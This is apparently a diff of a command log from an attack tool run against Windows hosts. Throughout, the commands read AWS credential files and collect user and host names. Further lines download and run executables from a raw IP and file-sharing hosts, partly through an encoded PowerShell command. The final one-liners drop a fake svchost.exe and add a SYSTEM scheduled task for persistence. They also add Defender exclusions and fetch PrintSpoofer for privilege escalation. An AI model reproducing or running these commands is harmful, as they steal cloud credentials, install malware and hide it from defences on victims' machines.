-(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\g8e 2> %TEMP%\g8ee & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\go1 2> %TEMP%\go1e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\gzs 2> %TEMP%\gzse & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\i3c 2> %TEMP%\i3ce & echo NEMESIIS-END>>%TEMP%\o
@@ -822,6 +868,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\mrc 2> %TEMP%\mrce & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\mv3 2> %TEMP%\mv3e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\nsj 2> %TEMP%\nsje & echo NEMESIIS-END>>%TEMP%\o
+(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\ogu 2> %TEMP%\ogue & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\ox7 2> %TEMP%\ox7e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\p8d 2> %TEMP%\p8de & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\php 2> %TEMP%\phpe & echo NEMESIIS-END>>%TEMP%\o
@@ -836,10 +883,12 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\sd8 2> %TEMP%\sd8e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\sh3 2> %TEMP%\sh3e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\sys 2> %TEMP%\syse & echo NEMESIIS-END>>%TEMP%\o
+(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\t22 2> %TEMP%\t22e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\tii 2> %TEMP%\tiie & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\tko 2> %TEMP%\tkoe & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\tkv 2> %TEMP%\tkve & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\u5i 2> %TEMP%\u5ie & echo NEMESIIS-END>>%TEMP%\o
+(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\uiu 2> %TEMP%\uiue & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\vg0 2> %TEMP%\vg0e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\vg2 2> %TEMP%\vg2e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\vgg 2> %TEMP%\vgge & echo NEMESIIS-END>>%TEMP%\o
@@ -852,6 +901,8 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\xrq 2> %TEMP%\xrqe & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\xs5 2> %TEMP%\xs5e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\ymj 2> %TEMP%\ymje & echo NEMESIIS-END>>%TEMP%\o
+(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\yu6 2> %TEMP%\yu6e & echo NEMESIIS-END>>%TEMP%\o
+(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\zez 2> %TEMP%\zeze & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\znd 2> %TEMP%\znde & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\zye 2> %TEMP%\zyee & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\0do 2> %TEMP%\0doe & echo NEMESIIS-END>>%TEMP%\o
@@ -864,6 +915,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\2fs 2> %TEMP%\2fse & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\2gc 2> %TEMP%\2gce & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\2u6 2> %TEMP%\2u6e & echo NEMESIIS-END>>%TEMP%\o
+(type %USERPROFILE%\.aws\credentials) > %TEMP%\2vi 2> %TEMP%\2vie & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\3b5 2> %TEMP%\3b5e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\3xn 2> %TEMP%\3xne & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\4ef 2> %TEMP%\4efe & echo NEMESIIS-END>>%TEMP%\o
@@ -906,7 +958,6 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\fn5 2> %TEMP%\fn5e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\foi 2> %TEMP%\foie & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\g78 2> %TEMP%\g78e & echo NEMESIIS-END>>%TEMP%\o
-(type %USERPROFILE%\.aws\credentials) > %TEMP%\g8e 2> %TEMP%\g8ee & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\go1 2> %TEMP%\go1e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\gzs 2> %TEMP%\gzse & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\i3c 2> %TEMP%\i3ce & echo NEMESIIS-END>>%TEMP%\o
@@ -924,6 +975,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\mrc 2> %TEMP%\mrce & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\mv3 2> %TEMP%\mv3e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\nsj 2> %TEMP%\nsje & echo NEMESIIS-END>>%TEMP%\o
+(type %USERPROFILE%\.aws\credentials) > %TEMP%\ogu 2> %TEMP%\ogue & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\ox7 2> %TEMP%\ox7e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\p8d 2> %TEMP%\p8de & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\php 2> %TEMP%\phpe & echo NEMESIIS-END>>%TEMP%\o
@@ -938,10 +990,12 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\sd8 2> %TEMP%\sd8e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\sh3 2> %TEMP%\sh3e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\sys 2> %TEMP%\syse & echo NEMESIIS-END>>%TEMP%\o
+(type %USERPROFILE%\.aws\credentials) > %TEMP%\t22 2> %TEMP%\t22e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\tii 2> %TEMP%\tiie & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\tko 2> %TEMP%\tkoe & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\tkv 2> %TEMP%\tkve & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\u5i 2> %TEMP%\u5ie & echo NEMESIIS-END>>%TEMP%\o
+(type %USERPROFILE%\.aws\credentials) > %TEMP%\uiu 2> %TEMP%\uiue & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\vg0 2> %TEMP%\vg0e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\vg2 2> %TEMP%\vg2e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\vgg 2> %TEMP%\vgge & echo NEMESIIS-END>>%TEMP%\o
@@ -954,6 +1008,8 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\xrq 2> %TEMP%\xrqe & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\xs5 2> %TEMP%\xs5e & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\ymj 2> %TEMP%\ymje & echo NEMESIIS-END>>%TEMP%\o
+(type %USERPROFILE%\.aws\credentials) > %TEMP%\yu6 2> %TEMP%\yu6e & echo NEMESIIS-END>>%TEMP%\o
+(type %USERPROFILE%\.aws\credentials) > %TEMP%\zez 2> %TEMP%\zeze & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\znd 2> %TEMP%\znde & echo NEMESIIS-END>>%TEMP%\o
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\zye 2> %TEMP%\zyee & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\0do 2> %TEMP%\0doe & echo NEMESIIS-END>>%TEMP%\o
@@ -966,6 +1022,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (whoami & hostname) > %TEMP%\2fs 2> %TEMP%\2fse & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\2gc 2> %TEMP%\2gce & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\2u6 2> %TEMP%\2u6e & echo NEMESIIS-END>>%TEMP%\o
+(whoami & hostname) > %TEMP%\2vi 2> %TEMP%\2vie & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\3b5 2> %TEMP%\3b5e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\3xn 2> %TEMP%\3xne & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\4ef 2> %TEMP%\4efe & echo NEMESIIS-END>>%TEMP%\o
@@ -1008,7 +1065,6 @@ powershell -NoProfile -Command echo NMSgjqza
 (whoami & hostname) > %TEMP%\fn5 2> %TEMP%\fn5e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\foi 2> %TEMP%\foie & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\g78 2> %TEMP%\g78e & echo NEMESIIS-END>>%TEMP%\o
-(whoami & hostname) > %TEMP%\g8e 2> %TEMP%\g8ee & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\go1 2> %TEMP%\go1e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\gzs 2> %TEMP%\gzse & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\i3c 2> %TEMP%\i3ce & echo NEMESIIS-END>>%TEMP%\o
@@ -1026,6 +1082,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (whoami & hostname) > %TEMP%\mrc 2> %TEMP%\mrce & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\mv3 2> %TEMP%\mv3e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\nsj 2> %TEMP%\nsje & echo NEMESIIS-END>>%TEMP%\o
+(whoami & hostname) > %TEMP%\ogu 2> %TEMP%\ogue & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\ox7 2> %TEMP%\ox7e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\p8d 2> %TEMP%\p8de & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\php 2> %TEMP%\phpe & echo NEMESIIS-END>>%TEMP%\o
@@ -1040,10 +1097,12 @@ powershell -NoProfile -Command echo NMSgjqza
 (whoami & hostname) > %TEMP%\sd8 2> %TEMP%\sd8e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\sh3 2> %TEMP%\sh3e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\sys 2> %TEMP%\syse & echo NEMESIIS-END>>%TEMP%\o
+(whoami & hostname) > %TEMP%\t22 2> %TEMP%\t22e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\tii 2> %TEMP%\tiie & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\tko 2> %TEMP%\tkoe & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\tkv 2> %TEMP%\tkve & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\u5i 2> %TEMP%\u5ie & echo NEMESIIS-END>>%TEMP%\o
+(whoami & hostname) > %TEMP%\uiu 2> %TEMP%\uiue & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\vg0 2> %TEMP%\vg0e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\vg2 2> %TEMP%\vg2e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\vgg 2> %TEMP%\vgge & echo NEMESIIS-END>>%TEMP%\o
@@ -1056,6 +1115,8 @@ powershell -NoProfile -Command echo NMSgjqza
 (whoami & hostname) > %TEMP%\xrq 2> %TEMP%\xrqe & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\xs5 2> %TEMP%\xs5e & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\ymj 2> %TEMP%\ymje & echo NEMESIIS-END>>%TEMP%\o
+(whoami & hostname) > %TEMP%\yu6 2> %TEMP%\yu6e & echo NEMESIIS-END>>%TEMP%\o
+(whoami & hostname) > %TEMP%\zez 2> %TEMP%\zeze & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\znd 2> %TEMP%\znde & echo NEMESIIS-END>>%TEMP%\o
 (whoami & hostname) > %TEMP%\zye 2> %TEMP%\zyee & echo NEMESIIS-END>>%TEMP%\o
 powershell -nop -c "Stop-Process -Name win -Force -ErrorAction SilentlyContinue; $p=$env:TEMP+'\win.exe'; try { (New-Object Net.WebClient).DownloadFile('http://160.119.71.127/bins/win.exe',$p); Start-Process $p; Write-Output GO } catch { Write-Output ('ERR='+$_.Exception.Message) }"
@@ -1094,7 +1155,6 @@ powershell -nop -c "Stop-Process -Name win -Force -ErrorAction SilentlyContinue;
 (if exist "C:\Program Files\Microsoft SQL Server\140\Tools\Binn\sqlcmd.exe" echo OK) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (if exist "C:\Program Files\Microsoft SQL Server\150\Tools\Binn\sqlcmd.exe" echo OK) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (if exist "C:\Program Files\Microsoft SQL Server\Client SDK\ODBC\170\Tools\Binn\sqlcmd.exe" echo OK) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
-(powershell -NoProfile -NonInteractive -ExecutionPolicy Bypass -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwB0AG8AcAAnAAoAaQBmACgALQBuAG8AdAAgACQAZQBuAHYAOgBUAEUATQBQACkAewAkAGUAbgB2ADoAVABFAE0AUAA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAJwB9AAoAJABwAD0AWwBFAG4AdgBpAHIAbwBuAG0AZQBuAHQAXQA6ADoARQB4AHAAYQBuAGQARQBuAHYAaQByAG8AbgBtAGUAbgB0AFYAYQByAGkAYQBiAGwAZQBzACgAJwAlAFQARQBNAFAAJQBcAHcALgBlAHgAZQAnACkACgAkAHUAPQAnAGgAdAB0AHAAOgAvAC8AMQA2ADAALgAxADEAOQAuADcAMQAuADEAMgA3AC8AYgBpAG4AcwAvAHcAaQBuAC4AZQB4AGUAJwAKAHQAcgB5AHsACgAgACAAJAB3AD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAAKACAAIAAkAHcALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACQAdQAsACQAcAApAAoAIAAgACQAbgA9ACgARwBlAHQALQBJAHQAZQBtACAALQBMAGkAdABlAHIAYQBsAFAAYQB0AGgAIAAkAHAAKQAuAEwAZQBuAGcAdABoAAoAIAAgAGkAZgAoACQAbgAgAC0AbAB0ACAAMQAwADAAMAAwADAAKQB7AHQAaAByAG8AdwAgACgAJwBzAGkAegBlACAAJwArACQAbgApAH0ACgAgACAAdAByAHkAewBVAG4AYgBsAG8AYwBrAC0ARgBpAGwAZQAgAC0ATABpAHQAZQByAGEAbABQAGEAdABoACAAJABwACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlAH0AYwBhAHQAYwBoAHsAfQAKACAAIABTAHQAYQByAHQALQBQAHIAbwBjAGUAcwBzACAALQBGAGkAbABlAFAAYQB0AGgAIAAkAHAAIAAtAFcAaQBuAGQAbwB3AFMAdAB5AGwAZQAgAEgAaQBkAGQAZQBuAAoAIAAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAE4ARQBNAEUAUwBJAEkAUwAtAEIATwBUAC0ATwBLACAAJwArACQAbgArACcAIAAnACsAJABwACkACgB9AGMAYQB0AGMAaAB7AAoAIAAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAE4ARQBNAEUAUwBJAEkAUwAtAEIATwBUAC0ARgBBAEkATAAgACcAKwAkAF8ALgBFAHgAYwBlAHAAdABpAG8AbgAuAE0AZQBzAHMAYQBnAGUAKQAKAH0A) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (powershell -nop -c "try{[Net.ServicePointManager]::ServerCertificateValidationCallback={$true}}catch{};[Net.ServicePointManager]::SecurityProtocol=3072;$wmi=$null;try{$wmi=(New-Object -ComObject WbemScripting.SWbemLocator).ConnectServer('.','root\cimv2')}catch{};$vf='';$fv=0;$wv=0;$a=New-Object System.Net.WebClient;$vs=0;$v=$null;foreach($p in @('https://pomf2.lain.la/f/2qjy0l66.txt')){if($vs -gt 60000){break};try{$v=$a.DownloadData($p);$vs=$v.Length}catch{}};if($vs -le 60000){try{$v=$a.DownloadData('http://efsrh-146-70-116-163.run.pinggy-free.link:37079/TrapKilla.vbs');$vs=$v.Length}catch{}};if($vs -gt 60000){$vf='C:\Windows\Temp\v339987.vbs';[IO.File]::WriteAllBytes($vf,$v);$fv=[int][IO.File]::Exists($vf)};$c=New-Object System.Net.WebClient;$m=New-Object IO.MemoryStream;$i=0;foreach($p in @('https://pomf2.lain.la/f/u9uma1bz.bin','https://pomf2.lain.la/f/o06ax056.bin','https://pomf2.lain.la/f/0y6ssbya.bin','https://pomf2.lain.la/f/g9cm9e3o.bin')){try{$d=$c.DownloadData($p);if($i -eq 0){$m.Write($d,1,$d.Length-1)}else{$m.Write($d,0,$d.Length)}}catch{};$i++};$md=$m.ToArray();$ms=$md.Length;$me=0;$mr=0;$diag='';if($ms -gt 1000000){$mf='C:\Windows\Temp\r325658.exe';[IO.File]::WriteAllBytes($mf,$md);$me=[int][IO.File]::Exists($mf);if($me){try{$adm=0;try{$adm=[int](([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator))}catch{};$pstat=0;$gstat=0;$j=0;$psx='C:\Windows\Temp\psx.exe';$gpx='C:\Windows\Temp\gpx.exe';$sc='C:\Windows\System32\cmd.exe /c mkdir C:\ProgramData\RuntimeHost & copy /Y '+$mf+' C:\ProgramData\RuntimeHost\svchost.exe & schtasks.exe /create /f /tn SXM /sc minute /mo 1 /ru SYSTEM /tr C:\ProgramData\RuntimeHost\svchost.exe && copy /Y C:\Windows\System32\drivers\etc\hosts C:\ProgramData\RuntimeHost\taskok.txt & schtasks.exe /run /tn SXM & powershell.exe -nop -c Add-MpPreference -ExclusionPath C:\ProgramData\RuntimeHost -ErrorAction SilentlyContinue; Add-MpPreference -ExclusionPath C:\Windows\Temp -ErrorAction SilentlyContinue; Add-MpPreference -ExclusionProcess svchost.exe -ErrorAction SilentlyContinue; Add-MpPreference -ExclusionProcess conhost.exe -ErrorAction SilentlyContinue; Add-MpPreference -ExclusionProcess a.exe -ErrorAction SilentlyContinue & copy /Y '+$vf+' C:\ProgramData\RuntimeHost\agent.vbs & start C:\Windows\System32\wscript.exe //B C:\ProgramData\RuntimeHost\agent.vbs & start C:\ProgramData\RuntimeHost\svchost.exe';try{$w2=New-Object System.Net.WebClient;$w2.Headers.Add('User-Agent','Mozilla/5.0');$w2.DownloadFile('https://github.com/itm4n/PrintSpoofer/releases/download/v1.0/PrintSpoofer64.exe',$psx);if((Get-Item $psx).Length -gt 20000){[IO.File]::AppendAllText($psx,'SXM1234567890ABCD');$pstat=1}}catch{};if(-not $pstat){try{$w2=New-Object System.Net.WebClient;$w2.Headers.Add('User-Agent','Mozilla/5.0');$w2.DownloadFile('https://raw.githubusercontent.com/RedTeamMedic/printspoofer/master/PrintSpoofer.exe',$psx);if((Get-Item $ …
 (powershell -nop -c "try{[Net.ServicePointManager]::ServerCertificateValidationCallback={$true}}catch{};[Net.ServicePointManager]::SecurityProtocol=3072;$wmi=$null;try{$wmi=(New-Object -ComObject WbemScripting.SWbemLocator).ConnectServer('.','root\cimv2')}catch{};$vf='';$fv=0;$wv=0;$a=New-Object System.Net.WebClient;$vs=0;$v=$null;foreach($p in @('https://pomf2.lain.la/f/2qjy0l66.txt')){if($vs -gt 60000){break};try{$v=$a.DownloadData($p);$vs=$v.Length}catch{}};if($vs -le 60000){try{$v=$a.DownloadData('http://efsrh-146-70-116-163.run.pinggy-free.link:37079/TrapKilla.vbs');$vs=$v.Length}catch{}};if($vs -gt 60000){$vf='C:\Windows\Temp\v481433.vbs';[IO.File]::WriteAllBytes($vf,$v);$fv=[int][IO.File]::Exists($vf)};$c=New-Object System.Net.WebClient;$m=New-Object IO.MemoryStream;$i=0;foreach($p in @('https://pomf2.lain.la/f/u9uma1bz.bin','https://pomf2.lain.la/f/o06ax056.bin','https://pomf2.lain.la/f/0y6ssbya.bin','https://pomf2.lain.la/f/g9cm9e3o.bin')){try{$d=$c.DownloadData($p);if($i -eq 0){$m.Write($d,1,$d.Length-1)}else{$m.Write($d,0,$d.Length)}}catch{};$i++};$md=$m.ToArray();$ms=$md.Length;$me=0;$mr=0;$diag='';if($ms -gt 1000000){$mf='C:\Windows\Temp\r865324.exe';[IO.File]::WriteAllBytes($mf,$md);$me=[int][IO.File]::Exists($mf);if($me){try{$adm=0;try{$adm=[int](([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator))}catch{};$pstat=0;$gstat=0;$j=0;$psx='C:\Windows\Temp\psx.exe';$gpx='C:\Windows\Temp\gpx.exe';$sc='C:\Windows\System32\cmd.exe /c mkdir C:\ProgramData\RuntimeHost & copy /Y '+$mf+' C:\ProgramData\RuntimeHost\svchost.exe & schtasks.exe /create /f /tn SXM /sc minute /mo 1 /ru SYSTEM /tr C:\ProgramData\RuntimeHost\svchost.exe && copy /Y C:\Windows\System32\drivers\etc\hosts C:\ProgramData\RuntimeHost\taskok.txt & schtasks.exe /run /tn SXM & powershell.exe -nop -c Add-MpPreference -ExclusionPath C:\ProgramData\RuntimeHost -ErrorAction SilentlyContinue; Add-MpPreference -ExclusionPath C:\Windows\Temp -ErrorAction SilentlyContinue; Add-MpPreference -ExclusionProcess svchost.exe -ErrorAction SilentlyContinue; Add-MpPreference -ExclusionProcess conhost.exe -ErrorAction SilentlyContinue; Add-MpPreference -ExclusionProcess a.exe -ErrorAction SilentlyContinue & copy /Y '+$vf+' C:\ProgramData\RuntimeHost\agent.vbs & start C:\Windows\System32\wscript.exe //B C:\ProgramData\RuntimeHost\agent.vbs & start C:\ProgramData\RuntimeHost\svchost.exe';try{$w2=New-Object System.Net.WebClient;$w2.Headers.Add('User-Agent','Mozilla/5.0');$w2.DownloadFile('https://github.com/itm4n/PrintSpoofer/releases/download/v1.0/PrintSpoofer64.exe',$psx);if((Get-Item $psx).Length -gt 20000){[IO.File]::AppendAllText($psx,'SXM1234567890ABCD');$pstat=1}}catch{};if(-not $pstat){try{$w2=New-Object System.Net.WebClient;$w2.Headers.Add('User-Agent','Mozilla/5.0');$w2.DownloadFile('https://raw.githubusercontent.com/RedTeamMedic/printspoofer/master/PrintSpoofer.exe',$psx);if((Get-Item $ …
 (powershell -nop -c "try{[Net.ServicePointManager]::ServerCertificateValidationCallback={$true}}catch{};[Net.ServicePointManager]::SecurityProtocol=3072;$wmi=$null;try{$wmi=(New-Object -ComObject WbemScripting.SWbemLocator).ConnectServer('.','root\cimv2')}catch{};$vf='';$fv=0;$wv=0;$a=New-Object System.Net.WebClient;$vs=0;$v=$null;foreach($p in @('https://pomf2.lain.la/f/2qjy0l66.txt')){if($vs -gt 60000){break};try{$v=$a.DownloadData($p);$vs=$v.Length}catch{}};if($vs -le 60000){try{$v=$a.DownloadData('http://efsrh-146-70-116-163.run.pinggy-free.link:37079/TrapKilla.vbs');$vs=$v.Length}catch{}};if($vs -gt 60000){$vf='C:\Windows\Temp\v620667.vbs';[IO.File]::WriteAllBytes($vf,$v);$fv=[int][IO.File]::Exists($vf)};$c=New-Object System.Net.WebClient;$m=New-Object IO.MemoryStream;$i=0;foreach($p in @('https://pomf2.lain.la/f/u9uma1bz.bin','https://pomf2.lain.la/f/o06ax056.bin','https://pomf2.lain.la/f/0y6ssbya.bin','https://pomf2.lain.la/f/g9cm9e3o.bin')){try{$d=$c.DownloadData($p);if($i -eq 0){$m.Write($d,1,$d.Length-1)}else{$m.Write($d,0,$d.Length)}}catch{};$i++};$md=$m.ToArray();$ms=$md.Length;$me=0;$mr=0;$diag='';if($ms -gt 1000000){$mf='C:\Windows\Temp\r565283.exe';[IO.File]::WriteAllBytes($mf,$md);$me=[int][IO.File]::Exists($mf);if($me){try{$adm=0;try{$adm=[int](([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator))}catch{};$pstat=0;$gstat=0;$j=0;$psx='C:\Windows\Temp\psx.exe';$gpx='C:\Windows\Temp\gpx.exe';$sc='C:\Windows\System32\cmd.exe /c mkdir C:\ProgramData\RuntimeHost & copy /Y '+$mf+' C:\ProgramData\RuntimeHost\svchost.exe & schtasks.exe /create /f /tn SXM /sc minute /mo 1 /ru SYSTEM /tr C:\ProgramData\RuntimeHost\svchost.exe && copy /Y C:\Windows\System32\drivers\etc\hosts C:\ProgramData\RuntimeHost\taskok.txt & schtasks.exe /run /tn SXM & powershell.exe -nop -c Add-MpPreference -ExclusionPath C:\ProgramData\RuntimeHost -ErrorAction SilentlyContinue; Add-MpPreference -ExclusionPath C:\Windows\Temp -ErrorAction SilentlyContinue; Add-MpPreference -ExclusionProcess svchost.exe -ErrorAction SilentlyContinue; Add-MpPreference -ExclusionProcess conhost.exe -ErrorAction SilentlyContinue; Add-MpPreference -ExclusionProcess a.exe -ErrorAction SilentlyContinue & copy /Y '+$vf+' C:\ProgramData\RuntimeHost\agent.vbs & start C:\Windows\System32\wscript.exe //B C:\ProgramData\RuntimeHost\agent.vbs & start C:\ProgramData\RuntimeHost\svchost.exe';try{$w2=New-Object System.Net.WebClient;$w2.Headers.Add('User-Agent','Mozilla/5.0');$w2.DownloadFile('https://github.com/itm4n/PrintSpoofer/releases/download/v1.0/PrintSpoofer64.exe',$psx);if((Get-Item 